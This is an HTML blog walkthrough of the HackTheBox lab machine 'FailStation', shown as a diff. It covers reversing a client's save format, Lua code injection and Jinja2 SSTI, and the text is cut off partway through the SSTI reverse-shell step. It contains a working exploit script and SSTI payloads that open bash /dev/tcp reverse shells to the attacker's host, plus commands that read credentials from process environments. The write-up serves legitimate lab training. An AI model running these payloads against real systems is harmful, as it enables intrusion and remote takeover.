@@ -1,0 +1,802 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="color-scheme" content="dark">
+    <meta name="theme-color" content="#0b1114">
+    <meta name="description" content="Full walkthrough of HackTheBox&#39;s FailStation (Medium): reverse-engineering a Rust client to find a hidden API and custom save format, chaining that into Lua code execution, pivoting through a leaderboard SSTI, and forging a firmware signature with a hash length-extension attack to get root.">
+    <!-- CSP via meta (GitHub Pages cannot send headers). No inline scripts/styles are used anywhere. -->
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com; font-src https://cdnjs.cloudflare.com; img-src 'self' data: https://www.hackthebox.com; connect-src 'none'; object-src 'none'; base-uri 'self'; form-action 'self'">
+    <meta name="google-site-verification" content="5OyKw1aUQ8X818R7vzp-ykhVG2Vx1iujYxZjFb8giOY" />
+    <title>HTB Machine: FailStation — Full Walkthrough - r3yshellz BLOG</title>
+    <link rel="icon" href="data:,">
+    <link rel="stylesheet" href="/css/style.css">
+    <!-- Icon font only (decorative icons are aria-hidden) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+    <script src="/js/script.js" defer></script>
+</head>
+<body class="writeup-page">
+    <a class="skip-link" href="#main">Skip to content</a>
+
+    <!-- SITE HEADER: sticky bar on mobile, fixed sidebar on desktop -->
+    <header class="site-header">
+        <a class="brand" href="/" aria-label="r3yshellz - go to homepage">
+            <img src="/img/profile.png" alt="" class="profile-pic" width="1024" height="1024" decoding="async">
+            <span class="brand-text">
+                <span class="nickname">r3yshellz</span>
+                <span class="motto">"Hunt Logic, Not Luck"</span>
+            </span>
+        </a>
+
+        <nav class="primary-nav" aria-label="Primary">
+            <a href="/" class="nav-link"><i class="fa-solid fa-house" aria-hidden="true"></i> <span>HOMEPAGE</span></a>
+            <a href="/writeups" class="nav-link" aria-current="page"><i class="fas fa-folder-open" aria-hidden="true"></i> <span>WRITEUPS</span></a>
+            <a href="/profile" class="nav-link"><i class="fas fa-user-shield" aria-hidden="true"></i> <span>PROFILE</span></a>
+        </nav>
+
+        <nav class="social-icons" aria-label="Social links">
+            <a href="https://github.com/reyluchaabiell" target="_blank" rel="noopener noreferrer" aria-label="GitHub (opens in new tab)"><i class="fab fa-github" aria-hidden="true"></i></a>
+            <a href="https://www.linkedin.com/in/reylucha-biel/" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn (opens in new tab)"><i class="fab fa-linkedin" aria-hidden="true"></i></a>
+            <a href="https://www.instagram.com/reylucha_biel/" target="_blank" rel="noopener noreferrer" aria-label="Instagram (opens in new tab)"><i class="fab fa-instagram" aria-hidden="true"></i></a>
+            <a href="mailto:biellreyluchaa@gmail.com" aria-label="Send email"><i class="fas fa-envelope" aria-hidden="true"></i></a>
+        </nav>
+    </header>
+
+    <div class="page">
+        <main id="main" tabindex="-1">
+            <div class="content-inner">
+                <header class="writeup-hero">
+    <div class="hero-main">
+        <div class="hero-meta">
+            <span class="category-badge">BOOT2ROOT</span>
+            <span class="date-text"><i class="fas fa-calendar-alt" aria-hidden="true"></i> <time datetime="2026-12-23">23 Des 2026</time></span>
+        </div>
+        <h1 class="hero-title glitch">HTB Machine: FailStation — Full Walkthrough</h1>
+        
+        <ul class="tag-list" aria-label="Tags">
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> htb</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> boot2root</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> linux</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> lua</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> deserialization</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> ssti</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> length-extension</li>
+            
+        </ul>
+        
+    </div>
+
+    
+    <div class="hero-icon-wrap">
+        <img src="/img/failstation/failstation.webp" alt="" class="writeup-header-icon" width="60" height="60" decoding="async">
+    </div>
+    
+</header>
+
+
+<aside class="tldr-box" aria-labelledby="tldr-title">
+    <h2 id="tldr-title"><i class="fas fa-bolt" aria-hidden="true"></i> TL;DR (Executive Summary)</h2>
+    <p>A downloadable desktop client hides a backend save-sync API built on a custom binary format. Reversing that format gives Lua code execution for a foothold, a leaked database credential leads to a Jinja2 SSTI for lateral movement, and a SHA-512 length-extension attack against a firmware update service delivers root.</p>
+</aside>
+
+
+<!-- WRAPPER UTAMA: KONTEN DI KIRI, STRIP TOC DI KANAN SESUAI LINGKARAN MERAH -->
+<div class="writeup-layout-wrapper">
+    <main class="writeup-main-column">
+        <article class="writeup-content prose">
+            <table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Author</strong></td>
+<td>r3yshellz</td>
+</tr>
+<tr>
+<td><strong>Platform / Difficulty</strong></td>
+<td>HackTheBox Machine — Medium (845 xp) — Linux</td>
+</tr>
+<tr>
+<td><strong>Machine Author</strong></td>
+<td>ctrlzero</td>
+</tr>
+<tr>
+<td><strong>Core Techniques</strong></td>
+<td>Binary reverse engineering, insecure deserialization of a custom save format (Lua code injection), Jinja2 server-side template injection, database credential reuse, SHA-512 length-extension attack against a firmware signature, incron-based privilege escalation</td>
+</tr>
+</tbody>
+</table>
+<h3>Attack Chain Overview</h3>
+<pre><code class="language-mermaid">graph LR
+A[Nmap: only SSH + HTTP open] --&gt; B[Web enum: static site + hidden client download]
+B --&gt; C[Reverse the Rust client: finds fsn vhost + FSSV save format]
+C --&gt; D[Forge an FSSV save with a Lua RCE chunk]
+D --&gt; E[Shell as www-data]
+E --&gt; F[DB creds in process env -&gt; read leaderboard table]
+F --&gt; G[Jinja2 SSTI via display_name -&gt; /api/v1/top]
+G --&gt; H[Shell as fs-leaderboard]
+H --&gt; I[SHA-512 length-extension on firmware manifest signature]
+I --&gt; J[Forged update dropped -&gt; incron runs fw-verify as root]
+J --&gt; K[post_install sets SUID on /bin/bash -&gt; root]
+</code></pre>
+<h3><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h12M4 18h16"/></svg> Simple Explanation</h3>
+<p>Think of this box as a chain of three doors, and every door was left unlocked in a different, sneaky way. The front door is a game-store website that looks static, but it ships a downloadable client, and that client's file format turns out to let you smuggle in a tiny script that the server runs for you — that gets you a low-privilege shell. Behind that shell sits a database credential just sitting in plain text in a process's environment variables, and following that credential leads to a second door: a leaderboard that renders player names through a template engine instead of treating them as plain text, so a &quot;name&quot; can actually be code — that gets you a second, slightly more privileged shell. The last door is a firmware updater that &quot;signs&quot; its update files by hashing a secret key together with the data, instead of using a proper signing scheme — and because of how that type of hash function works internally, anyone who sees one valid signed file can extend it with their own extra data and compute a matching signature, without ever knowing the secret. That lets you forge a fake firmware update that runs your own code as root.</p>
+<hr>
+<h2>1. Challenge Description</h2>
+<p><strong>Machine Information</strong>
+FailStation is an HTB machine with a medium Linux skill level, focusing on website exploitation</p>
+<p><strong>Initial access info:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Target</td>
+<td><code>10.129.69.60</code> (FailStation, HTB)</td>
+</tr>
+<tr>
+<td>Initial Information</td>
+<td><code>&lt;empty&gt;</code></td>
+</tr>
+<tr>
+<td>Note</td>
+<td>No challenge files were provided — just the credentials above, typical of a real-world pentest simulation</td>
+</tr>
+</tbody>
+</table>
+<h2>2. Concepts You Need to Understand</h2>
+<ul>
+<li><strong>Insecure deserialization:</strong> When an application reads a file or network message and turns it back into live objects or executable logic without checking that the content is safe first. Here, the server does not just parse the uploaded save file — it executes a chunk of it as code. That is the difference between a parser and an interpreter: one reads data, the other obeys it.</li>
+<li><strong>Server-Side Template Injection (SSTI):</strong> Happens when user-controlled text ends up inside a template engine's rendering step instead of being treated as plain data. Jinja2 (Python's templating library) will happily evaluate <code>{{ 7*7 }}</code> as an expression if it is handed the text as a template rather than as a value — so if an attacker can control that text, they can control what the server executes.</li>
+<li><strong>Secret-prefix hashing vs. HMAC:</strong> A tempting but broken way to &quot;sign&quot; data is <code>hash(secret + message)</code>. Hash functions like SHA-256/SHA-512 process data in fixed-size blocks and expose their entire internal state as the output digest. If you know one valid <code>(message, hash)</code> pair, you can resume the hashing computation from that exposed state and keep going — appending your own data and producing a valid hash for <code>secret + message + padding + your_data</code>, without ever learning the secret. This is called a <strong>length-extension attack</strong>, and it is exactly why real signing schemes use HMAC (<code>hmac.new(key, message)</code>), which is built specifically to resist it.</li>
+<li><strong>incron:</strong> A filesystem-event version of cron — instead of running on a schedule, it watches a directory and runs a command whenever a file shows up (is created, modified, etc). If that command runs as root and the directory is writable by a lower-privileged account, then &quot;I can write a file here&quot; quietly becomes &quot;I can run code as root.&quot;</li>
+</ul>
+<h2>3. Reconstructing the Thought Process (Recon &amp; Analysis)</h2>
+<p><strong>What I saw first:</strong> A target with a short port list and a website that looked like a parody game store.
+<strong>Initial hypothesis:</strong> With so few open ports, the path to root almost certainly runs through the web application rather than through a service misconfiguration.
+<strong>Why that hypothesis made sense:</strong> Only two ports were open at all, and one of them is SSH — which is not useful without credentials. That leaves the HTTP service as the only realistic way in.</p>
+<h4>Step 1 — Network Reconnaissance</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Map out what is actually running on the target before doing anything else.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ nmap -sCV &lt;TARGET-IP&gt;
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-22 03:16 +0000
+Nmap scan report for 10.129.69.60 (10.129.69.60)
+Host is up (0.022s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp open  http    nginx
+|_http-title: FailStation: Play has absolute limits
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 10.23 seconds
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> Only two ports are open: SSH (22) and HTTP (80). With no credentials for SSH, the web application on port 80 is the only entry point worth pursuing. Whatever gets us a foothold is going to come out of that web service.</p>
+<h4>Step 2 — Web Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find an actual attack surface on the web application, not just a page to look at.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Checking the site itself</p>
+</blockquote>
+<p>The site is a fully static-looking storefront with a heavy game-store parody theme — fake titles like &quot;Astro Bricked&quot; and &quot;Grand Theft Autoupdate VI&quot; fill out a catalog page. It also exposes a sign-up/sign-in form, which is worth testing directly since it is the only interactive part of the page.</p>
+<blockquote>
+<p>Fingerprinting the stack</p>
+</blockquote>
+<pre><code class="language-bash">$ whatweb http://&lt;TARGET-IP&gt;/
+</code></pre>
+<blockquote>
+<p>Brute-forcing hidden directories and files</p>
+</blockquote>
+<pre><code class="language-bash">$ feroxbuster -u http://&lt;TARGET-IP&gt;/ -x asp,aspx,ashx,asmx,config,txt,html,zip,bak,old \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt
+</code></pre>
+<blockquote>
+<p>Looking at the raw page source</p>
+</blockquote>
+<pre><code class="language-bash">$ curl -si http://&lt;TARGET-IP&gt;
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<p>Signing up and signing in through the form does not unlock any visible feature — it is a dead end on its own.</p>
+<pre><code class="language-text">http://10.129.69.60/ [200 OK] HTML5, HTTPServer[nginx], PasswordField[password], Title[FailStation: Play has absolute limits]
+</code></pre>
+<p>The frontend is served by nginx.</p>
+<pre><code class="language-text">403      GET       86l      320w     4030c   (auto-filtered 404-like response)
+200      GET     1916l     3771w    34486c   http://10.129.69.60/css/styles.css
+405      GET        0l        0w        0c   http://10.129.69.60/api/signout
+401      GET        1l        3w       26c   http://10.129.69.60/api/me
+200      GET    30619l   152350w  4194304c   http://10.129.69.60/downloads/failstation-client (truncated to size limit)
+200      GET      777l     3348w    40367c   http://10.129.69.60/
+[...dozens of 404s against /api/experiments* and similar guessed paths — no hits...]
+</code></pre>
+<p>Two things matter in that output: there is clearly an <code>/api/</code> backend behind this &quot;static&quot; site (<code>/api/me</code> returns <code>401</code>, not <code>404</code>; <code>/api/signout</code> returns <code>405</code>), and there is a large downloadable file at <code>/downloads/failstation-client</code>.</p>
+<pre><code class="language-html">&lt;a class=&quot;link-quiet&quot; href=&quot;/downloads/failstation-client&quot; download&gt;Get the client&lt;/a&gt;
+</code></pre>
+<p>The frontend links to that same client download directly.</p>
+<pre><code class="language-text">await postJson(`/api/${signMode}`, fields);
+fetch('/api/me')
+</code></pre>
+<p>The page's own JavaScript confirms the app talks to a JSON REST API (<code>/api/signup</code>, <code>/api/signin</code>, <code>/api/signout</code>, <code>/api/me</code>) for authentication.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> The website itself is just a static showcase — the sign-up/sign-in flow does not expose anything useful by itself. But it does two important things: it confirms a separate backend API exists, and it hands us a 4 MB downloadable client binary. That client is the real way in — the actual business logic (save handling, the custom file format, and whatever runs server-side) is designed to be reached only through it, not through the website.</p>
+<h2>4. Exploitation Process</h2>
+<h4>Step 3 — Binary Analysis &amp; Exploitation of Insecure Deserialization</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Reverse-engineer the downloadable client to recover its save format and hidden API, validate every assumption against the live server, and turn that into code execution as <code>www-data</code>.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Identify the client and extract what it leaks</p>
+</blockquote>
+<pre><code class="language-bash">$ file failstation-client
+$ strings failstation-client | grep -iE &quot;http|api|failstation|key|password|token|fssv&quot;
+$ echo &quot;&lt;TARGET-IP&gt; failstation.htb fsn.failstation.htb&quot; | sudo tee -a /etc/hosts
+$ curl -si http://fsn.failstation.htb/
+</code></pre>
+<p>The binary is a stripped Rust GUI application (built on <code>egui</code>/<code>ureq</code>). We never actually need to run it — its embedded strings already reveal a second virtual host (<code>fsn.failstation.htb</code>), the full API map, a Lua save-logic template, and the exact parser error messages it expects back. That last part matters: those error strings turn the server into an oracle we can use to validate guesses about the save format.</p>
+<blockquote>
+<p>Authenticate and map the save API</p>
+</blockquote>
+<pre><code class="language-bash">$ curl -si -c www.cookies -X POST http://failstation.htb/api/signup \
+    -H 'Content-Type: application/json' \
+    -d '{&quot;name&quot;:&quot;pro&quot;,&quot;email&quot;:&quot;pro@htb.htb&quot;,&quot;password&quot;:&quot;Password123!&quot;}'
+
+$ SESS=$(awk '$6==&quot;fs_session&quot;{print $7}' www.cookies)
+
+$ for p in /api/saves /api/saves/1 /api/me /api/signin; do
+    printf &quot;%-16s &quot; &quot;$p&quot;
+    curl -s -o /dev/null -w &quot;%{http_code}\n&quot; -H &quot;Cookie: fs_session=$SESS&quot; &quot;http://fsn.failstation.htb$p&quot;
+  done
+</code></pre>
+<p>This maps out which endpoints actually exist on the <code>fsn</code> vhost before trying to use any of them.</p>
+<blockquote>
+<p>Recover the FSSV header and chunk framing by brute-forcing against the live parser</p>
+</blockquote>
+<pre><code class="language-python"># version.py — let the parser's own error messages reveal the supported version
+text = b'-- probe\n'
+def chunk5(d): return bytes([5]) + struct.pack('&lt;I', len(d)) + d
+for v in range(0, 10):
+    p = b'FSSV' + struct.pack('&lt;H', v) + chunk5(text)
+    r = requests.post(URL, headers=H, data=p)
+    print(v, r.status_code, r.text[:80])
+</code></pre>
+<pre><code class="language-asm">526e2e: movzx eax, WORD PTR [r12+0x4]
+526e34: cmp   ax, 0x2          ; disassembly confirms version == 2 (u16 LE)
+</code></pre>
+<p>The server's error strings confirm the format is <code>&quot;FSSV&quot; + u16 little-endian version=2</code>, and chunk framing is <code>[u8 type][u32 LE length][data]</code>, with chunk type 5 carrying Lua text.</p>
+<blockquote>
+<p>Find the length-prefix trap</p>
+</blockquote>
+<pre><code class="language-text">probe len=9    -&gt; length bytes 09 00 00 00  (valid UTF-8)      -&gt; passed the game check
+full  len~700  -&gt; length bytes BC 02 00 00  (0xBC invalid)     -&gt; &quot;not valid UTF-8&quot;
+L = 601389     -&gt; length bytes 2D 2D 09 00  -&gt; too big for nginx (413)
+L = 11565      -&gt; length bytes 2D 2D 00 00  -&gt; valid UTF-8 (&quot;--\0\0&quot;) AND small enough
+</code></pre>
+<p>The parser feeds its own 4-byte length prefix into the Lua source as if it were part of the text, and then UTF-8-validates the whole thing. Padding our Lua chunk to exactly 11,565 bytes makes those four length bytes read as <code>--\0\0</code> — which is itself a valid Lua comment, so it does not break the script, and it is valid UTF-8, so it passes the check.</p>
+<blockquote>
+<p>Weaponize the save and catch a shell</p>
+</blockquote>
+<pre><code class="language-python"># exploit.py (final, working)
+import struct, requests, pathlib
+sess = next(f.split('\t')[6] for f in pathlib.Path('www.cookies').read_text().splitlines()
+            if len(f.split('\t')) &gt;= 7 and f.split('\t')[5] == 'fs_session')
+URL = &quot;http://fsn.failstation.htb/api/saves/flapital&quot;
+H   = {&quot;Cookie&quot;: f&quot;fs_session={sess}&quot;, &quot;Content-Type&quot;: &quot;application/octet-stream&quot;}
+def chunk(t, d): return bytes([t]) + struct.pack('&lt;I', len(d)) + d
+
+L = 0x2D2D  # 11565 -&gt; length bytes &quot;--\0\0&quot; (Lua comment + valid UTF-8)
+logic = (
+    '-- FailStation Cloud save logic for flapital\n'
+    'local score = (save and save.score) or 0\n'
+    'os.execute(&quot;bash -c \'bash -i &gt;&amp; /dev/tcp/10.10.15.134/4444 0&gt;&amp;1\'&quot;)\n'
+    'return { score = score }\n'
+).encode()
+logic += b' ' * (L - len(logic))                 # pad to the magic length
+
+payload = (b'FSSV' + struct.pack('&lt;H', 2)
+           + chunk(1, b'flapital')               # slug chunk (required by the game check)
+           + chunk(5, logic))                    # Lua RCE chunk (must come last)
+r = requests.post(URL, headers=H, data=payload)
+print(r.status_code, r.text)
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">connect to [10.10.15.134] from (UNKNOWN) [10.129.69.60] 33402
+www-data@failstation:/srv/failstation/dist$ whoami
+www-data
+www-data@failstation:/srv/failstation/dist$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> Everything traces back to one downloadable file. The stripped Rust client leaks a hidden <code>fsn</code> save vhost and reveals that saves are <code>FSSV</code> version-2 containers made of typed chunks — type 1 is a string holding the game's slug, type 5 is raw Lua logic the server executes. Each piece of the format was validated step by step against the server's own error messages: magic bytes accepted, version brute-forced to 2 and confirmed in the disassembly, chunk framing confirmed, and the confusing &quot;invalid UTF-8&quot; error traced back to the length prefix itself leaking into the Lua source, fixed by choosing a chunk length (11,565 bytes) whose little-endian bytes form a valid UTF-8 Lua comment. The final piece — a &quot;different game&quot; error — came from disassembly showing the slug has to live in its own type-1 chunk rather than inside the Lua text. Because the server runs that Lua with no sandboxing, <code>os.execute</code> gives us a shell as <code>www-data</code>.</p>
+<h4>Step 4 — Post-Exploitation Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Look for credentials or a vulnerability that lets us escalate beyond <code>www-data</code>.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Stabilize the shell</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:/srv/failstation/dist$ python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+# Ctrl+Z, then: stty raw -echo; fg, then press Enter twice
+www-data@failstation:/srv/failstation/dist$ export TERM=xterm-256color
+</code></pre>
+<blockquote>
+<p>Map local network services and running processes</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ ss -tulnp
+www-data@failstation:~$ ps aux
+</code></pre>
+<blockquote>
+<p>Read environment variables from a running process</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ cat /proc/&lt;PID&gt;/environ | tr '\0' '\n'
+</code></pre>
+<p>The PID will differ between target instances, so check <code>ps aux</code> first to identify the right process before running this.</p>
+<blockquote>
+<p>Check whether the leaked database credential actually works</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ mysql -u fsn -p'&lt;REDACTED&gt;' -h 127.0.0.1 failstation
+www-data@failstation:~$ python3 -c &quot;import pymysql; print('pymysql OK', pymysql.__version__)&quot;
+</code></pre>
+<p>The <code>mysql</code> client is not installed on the box, but the <code>pymysql</code> Python module is available, so that is the way in instead.</p>
+<blockquote>
+<p>Enumerate the database structure before touching any data</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ python3 -c &quot;
+import pymysql
+c=pymysql.connect(host='127.0.0.1',user='fsn',password='&lt;REDACTED&gt;',database='failstation')
+cur=c.cursor()
+cur.execute('SHOW TABLES')
+for t in cur.fetchall(): print(t[0])
+cur.execute('DESCRIBE leaderboard')
+for col in cur.fetchall(): print(col)
+c.close()
+&quot;
+</code></pre>
+<p>Looking at the schema before querying real rows matters: we need to know which columns are attacker-reachable strings before deciding what to do with them.</p>
+<blockquote>
+<p>Probe local-only ports found earlier</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ for port in 8080 8081 9000; do
+  for path in / /api /api/health /api/leaderboard /api/scores /api/v1/top /leaderboard /health; do
+    echo &quot;=== $port$path ===&quot;
+    curl -s -o /dev/null -w &quot;%{http_code}\n&quot; http://127.0.0.1:$port$path
+  done
+done
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">tcp   LISTEN 0      128        127.0.0.1:8080      0.0.0.0:*
+tcp   LISTEN 0      128        127.0.0.1:8081      0.0.0.0:*    users:((&quot;fsn&quot;,pid=1942,fd=10))
+tcp   LISTEN 0      128        127.0.0.1:9000      0.0.0.0:*
+</code></pre>
+<pre><code class="language-text">fs-lead+    1430  ... /usr/bin/python3 /opt/fs-leaderboard/app.py
+www-data    1936  ... /srv/failstation/dist/fsn
+</code></pre>
+<p>Three internal-only ports are listening, and one process stands out: a separate <code>fs-leaderboard</code> service running as its own user.</p>
+<pre><code class="language-text">DATABASE_URL=mysql://fsn:&lt;REDACTED&gt;@127.0.0.1:3306/failstation
+BIND_ADDR=127.0.0.1:8081
+</code></pre>
+<p>The <code>fsn</code> process's own environment contains the database credential in plain text.</p>
+<pre><code class="language-text">games
+leaderboard
+saves
+sessions
+</code></pre>
+<p>The credential works, and gives read/write access to four tables.</p>
+<pre><code class="language-text">('user_id', 'bigint(20) unsigned', 'NO', 'PRI', None, '')
+('game_id', 'bigint(20) unsigned', 'NO', 'PRI', None, '')
+('display_name', 'varchar(190)', 'NO', '', None, '')
+('score', 'varchar(190)', 'NO', '', None, '')
+('rank_score', 'bigint(20) unsigned', 'NO', '', '0', '')
+</code></pre>
+<p><code>display_name</code> is a 190-character string field, which is exactly the kind of column worth watching: it is text, not a number, and its name strongly suggests it gets displayed somewhere.</p>
+<pre><code class="language-text">=== 9000/api/v1/top ===
+200
+</code></pre>
+<pre><code class="language-json">{
+  &quot;flapital&quot;:    { &quot;entries&quot;: [{&quot;line&quot;: &quot;#1 NeonJester81 — 1775 pts&quot;, &quot;name&quot;: &quot;NeonJester81&quot;, &quot;rank&quot;: 1, &quot;score&quot;: &quot;1775&quot;}, &quot;...&quot;], &quot;title&quot;: &quot;Flapital&quot; },
+  &quot;pay2slither&quot;: { &quot;entries&quot;: [{&quot;line&quot;: &quot;#1 VortexPro11 — 11931 pts&quot;, &quot;name&quot;: &quot;VortexPro11&quot;, &quot;rank&quot;: 1, &quot;score&quot;: &quot;11931&quot;}, &quot;...&quot;], &quot;title&quot;: &quot;Pay2Slither&quot; }
+}
+</code></pre>
+<p>The <code>line</code> field (<code>#1 NeonJester81 — 1775 pts</code>) is clearly built server-side from <code>name</code> and <code>score</code>, which match the leaderboard table's columns exactly.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> The chain from here is: the <code>fsn</code> service's own environment hands us a working database credential, which we can only use through <code>pymysql</code> since no MySQL client is installed. The <code>leaderboard</code> table has a string column, <code>display_name</code>, that is both directly attacker-writable (we have database access) and gets rendered into a public-facing API response at <code>127.0.0.1:9000/api/v1/top</code>, served by the separate <code>fs-leaderboard</code> process. If that rendering step uses a template engine on <code>display_name</code> instead of treating it as plain text, that is a server-side template injection waiting to happen.</p>
+<h4>Step 5 — SSTI Exploitation and Lateral Movement</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Confirm and weaponize the suspected template injection to get a shell as <code>fs-leaderboard</code>.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Write the top-scoring row's display_name with a minimal SSTI probe</p>
+</blockquote>
+<pre><code class="language-python">import pymysql
+conn = pymysql.connect(host='127.0.0.1', user='fsn', password='&lt;REDACTED&gt;', database='failstation')
+cur = conn.cursor()
+cur.execute(&quot;SELECT user_id, game_id FROM leaderboard WHERE game_id=1 ORDER BY rank_score DESC LIMIT 1&quot;)
+uid, gid = cur.fetchone()
+cur.execute(&quot;UPDATE leaderboard SET display_name=%s, score='999999', rank_score=999999 &quot;
+            &quot;WHERE user_id=%s AND game_id=%s&quot;, (&quot;{{7*7}}&quot;, uid, gid))
+conn.commit()
+</code></pre>
+<p>Pushing the change through the top row's <code>rank_score</code> guarantees it will appear first in the rendered list, making the result easy to spot.</p>
+<blockquote>
+<p>Trigger the render and read it back</p>
+</blockquote>
+<pre><code class="language-bash">www-data@failstation:~$ curl -s http://127.0.0.1:9000/api/v1/top
+</code></pre>
+<blockquote>
+<p>Escalate the probe to command execution</p>
+</blockquote>
+<pre><code class="language-python">payload = &quot;{{cycler.__init__.__globals__.os.popen('id').read()}}&quot;
+# ... same update query, with payload in place of &quot;{{7*7}}&quot;
+</code></pre>
+<blockquote>
+<p>Get a reverse shell</p>
+</blockquote>
+<pre><code class="language-bash"># listener first
+$ rlwrap nc -lvnp 4445
+</code></pre>
+<pre><code class="language-python">payload = (
+    &quot;{{cycler.__init__.__globals__.os.popen(&quot;
+    f&quot;'bash -c \&quot;bash -i &gt;&amp; /dev/tcp/{IP}/{PORT} 0&gt;&amp;1 &amp;\&quot;'&quot;
+    &quot;).read()}}&quot;
+)
+assert len(payload) &lt;= 190   # must fit the display_name column
